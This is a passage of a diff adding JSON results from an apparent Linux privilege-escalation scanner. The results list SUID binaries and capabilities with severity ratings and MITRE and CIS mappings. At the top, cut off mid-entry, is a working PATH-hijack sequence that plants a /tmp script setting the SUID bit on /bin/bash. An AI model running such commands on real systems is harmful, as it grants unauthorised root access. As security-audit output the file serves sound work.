+        "echo '#!/bin/bash' > /tmp/TARGET_BINARY",
+        "echo 'chmod +s /bin/bash' >> /tmp/TARGET_BINARY",
+        "chmod +x /tmp/TARGET_BINARY",
+        "export PATH=/tmp:$PATH"
+      ],
+      "certainty": "conditional",
+      "mitre_attack": "T1574.007 - Path Interception by PATH Environment Variable",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "capabilities",
+      "severity": "INFO",
+      "binary": "tcpdump",
+      "full_path": "/usr/bin/tcpdump",
+      "caps": "cap_net_admin+eip",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "conditional",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "HIGH",
+      "binary": "chfn",
+      "full_path": "/usr/bin/chfn",
+      "note": "Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+      "commands": [
+        "# Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+        "strings /usr/bin/chfn  # look for relative command calls without full path",
+        "ltrace /usr/bin/chfn 2>/dev/null | head -20  # trace library/system calls"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "# Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+        "strings /usr/bin/chfn  # look for relative command calls without full path",
+        "ltrace /usr/bin/chfn 2>/dev/null | head -20  # trace library/system calls"
+      ],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "HIGH",
+      "binary": "mount.nfs",
+      "full_path": "/usr/sbin/mount.nfs",
+      "note": "Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+      "commands": [
+        "# Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+        "strings /usr/sbin/mount.nfs  # look for relative command calls without full path",
+        "ltrace /usr/sbin/mount.nfs 2>/dev/null | head -20  # trace library/system calls"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "# Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+        "strings /usr/sbin/mount.nfs  # look for relative command calls without full path",
+        "ltrace /usr/sbin/mount.nfs 2>/dev/null | head -20  # trace library/system calls"
+      ],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "sudo",
+      "full_path": "/usr/bin/sudo",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "newgrp",
+      "full_path": "/usr/bin/newgrp",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "mount",
+      "full_path": "/usr/bin/mount",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "umount",
+      "full_path": "/usr/bin/umount",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "chsh",
+      "full_path": "/usr/bin/chsh",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "passwd",
+      "full_path": "/usr/bin/passwd",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "gpasswd",
+      "full_path": "/usr/bin/gpasswd",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 20,
+    "modules_total": 30,
+    "modules_matched": 28,
+    "modules_without_section": [
+      "doas",
+      "ssh_keys"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
